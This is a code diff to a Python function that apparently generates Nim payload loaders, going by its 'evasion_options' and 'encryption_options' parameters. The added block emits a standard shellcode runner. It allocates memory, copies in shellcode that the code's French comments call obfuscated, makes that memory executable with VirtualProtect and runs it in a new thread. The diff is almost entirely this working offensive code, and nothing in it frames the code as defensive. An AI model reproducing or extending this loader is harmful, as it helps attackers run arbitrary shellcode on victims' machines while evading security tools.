@@ -67,10 +67,49 @@ def generate_main_function(evasion_options,encryption_options):
             "  discard CloseHandle(thread)"
         ])
 
+    if evasion_options["default"]:
+        main.extend([
+            "  let processId = GetCurrentProcessId()",
+            "  echo \"Current process ID: \", processId",
+            "  ",
+            "  # Allouer mémoire",
+            "  var allocated: LPVOID = VirtualAlloc(nil, shellcode.len, MEM_COMMIT, PAGE_READWRITE)",
+            "  # Copier le shellcode obfusqué",
+            "  copyMem(allocated, unsafeAddr shellcode[0], shellcode.len)",
+            "  ",
+            "  var oldProtect: DWORD",
+            "  ",
+            "  discard VirtualProtect(allocated , cast[SIZE_T](shellcode.len), ",
+            "                         PAGE_EXECUTE_READ, addr oldProtect)",
+            "  ",
+            "  # Créer le thread",
+            "  var threadId: DWORD",
+            "  let thread = CreateThread(",
+            "    nil,",
+            "    0,",
+            "    cast[LPTHREAD_START_ROUTINE](allocated),",
+            "    nil,",
+            "    0,",
+            "    addr threadId",
+            "  )",
+            "  ",
+            "  if thread == 0:",
+            "    echo \"Thread creation failed\"",
+            "    discard VirtualFree(allocated, 0, MEM_RELEASE)",
+            "    return",
+            "  ",
+            "  echo \"Thread created with ID: \", threadId",
+            "  discard WaitForSingleObject(thread, INFINITE)",
+            "  discard CloseHandle(thread)",
+            "  ",
+            "  # Nettoyer",
+            "  discard VirtualFree(allocated, 0, MEM_RELEASE)"
+        ])
+
     main.extend([
-            "",
-            "when isMainModule:",
-            "  Main()"
+        "",
+        "when isMainModule:",
+        "  Main()"
         ])
     return "\n".join(main)
 
